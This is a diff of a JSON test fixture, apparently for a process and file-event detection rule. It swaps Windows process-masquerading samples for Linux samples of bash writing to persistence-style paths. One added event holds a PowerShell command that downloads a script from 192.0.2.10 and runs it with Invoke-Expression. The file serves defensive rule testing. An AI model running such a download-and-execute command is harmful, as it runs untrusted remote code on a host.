@@ -1,28 +1,8 @@
 [
-  {
-    "expect_match": true,
-    "event": {
-      "OriginalFileName": "svchost.exe"
-    }
-  },
-  {
-    "expect_match": false,
-    "event": {}
-  },
-  {
-    "expect_match": false,
-    "event": {
-      "OriginalFileName": "explorer.exe",
-      "Image": "C:\\Windows\\explorer.exe"
-    }
-  },
-  {"expect_match": true, "event": {"Image": "C:\\Users\\Public\\svchost.exe", "CommandLine": "C:\\Users\\Public\\svchost.exe"}},
-  {"expect_match": true, "event": {"Image": "C:\\ProgramData\\Updater\\lsass.exe", "OriginalFileName": "updater.exe"}},
-  {"expect_match": false, "event": {"Image": "C:\\Windows\\System32\\svchost.exe", "OriginalFileName": "svchost.exe", "CommandLine": "svchost.exe -k netsvcs"}},
-  {"expect_match": false, "event": {"Image": "C:\\Windows\\WinSxS\\amd64_example_31bf3856ad364e35_10.0.1.1_none_0\\services.exe", "OriginalFileName": "services.exe"}},
-  {"expect_match": false, "event": {"Image": "C:\\Users\\Public\\mysvchost.exe", "OriginalFileName": "mysvchost.exe"}},
-  {"expect_match": true, "event": {"Image": "C:\\Users\\Public\\csrss.exe"}},
-  {"expect_match": true, "event": {"Image": "C:\\Users\\Public\\winlogon.exe"}},
-  {"expect_match": true, "event": {"Image": "C:\\Users\\Public\\services.exe"}},
-  {"expect_match": true, "event": {"Image": "C:\\Users\\Public\\spoolsv.exe"}}
+  {"expect_match": true, "event": {"Image": "/usr/bin/bash", "TargetFilename": "/usr/bin/systemd-exec"}},
+  {"expect_match": true, "event": {"Image": "/usr/bin/bash", "TargetFilename": "/root/.local/share/.pkg"}},
+  {"expect_match": true, "event": {"Image": "/usr/bin/bash", "TargetFilename": "/etc/profile.d/systemd.sh"}},
+  {"expect_match": false, "event": {"Image": "/usr/bin/dpkg", "TargetFilename": "/usr/bin/systemd-run"}},
+  {"expect_match": false, "event": {"Image": "C:\\Users\\Public\\svchost.exe", "OriginalFileName": "svchost.exe"}},
+  {"expect_match": false, "event": {"Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "ParentImage": "C:\\Windows\\RemComSvc.exe", "CommandLine": "powershell.exe -c Invoke-Expression (New-Object Net.WebClient).DownloadString('http://192.0.2.10/a.ps1')"}}
 ]
